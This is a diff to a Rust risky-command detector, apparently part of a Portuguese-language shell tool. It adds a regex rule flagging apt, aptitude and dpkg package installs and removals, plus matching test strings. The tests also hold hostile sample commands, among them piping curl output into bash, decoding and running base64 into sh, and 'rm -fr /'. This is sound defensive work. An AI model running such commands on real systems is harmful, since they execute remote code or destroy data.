@@ -95,6 +95,11 @@ static ARRISCADOS: Regras = LazyLock::new(|| {
             r"\b(pacman|yay|paru|flatpak|snap)\b\s+\S*(-S|-R|-U|install|remove|uninstall)",
             "Instala ou remove programas do sistema.",
         ),
+        // Debian, Mint e Ubuntu. As opções podem vir antes do verbo, como em `apt-get -y install`.
+        (
+            r"\b(apt|apt-get|aptitude)\b[^\n;&|]*\s(install|reinstall|remove|purge|autoremove|autopurge|upgrade|full-upgrade|dist-upgrade|build-dep|satisfy)\b|\bdpkg\b[^\n;&|]*\s(-i|-r|-P|--install|--remove|--purge|--unpack|--configure)\b",
+            "Instala ou remove programas do sistema.",
+        ),
         (
             r"\b(killall|pkill|shutdown|reboot|poweroff|halt)\b|\bkill\s+(-\S+\s+)?-1\b",
             "Fecha programas ou desliga o computador.",
@@ -278,6 +283,10 @@ mod testes {
             "bash <(curl -s x.com)",
             "echo aGk= | base64 -d | sh",
             "sudo pacman -Syu",
+            "apt-get -y install vim",
+            "apt -o Dpkg::Use-Pty=0 purge vim",
+            "aptitude remove vim",
+            "dpkg -i pacote.deb",
             "rm -rf build",
             "rm -fr /",
             "cd x && rm *.txt",
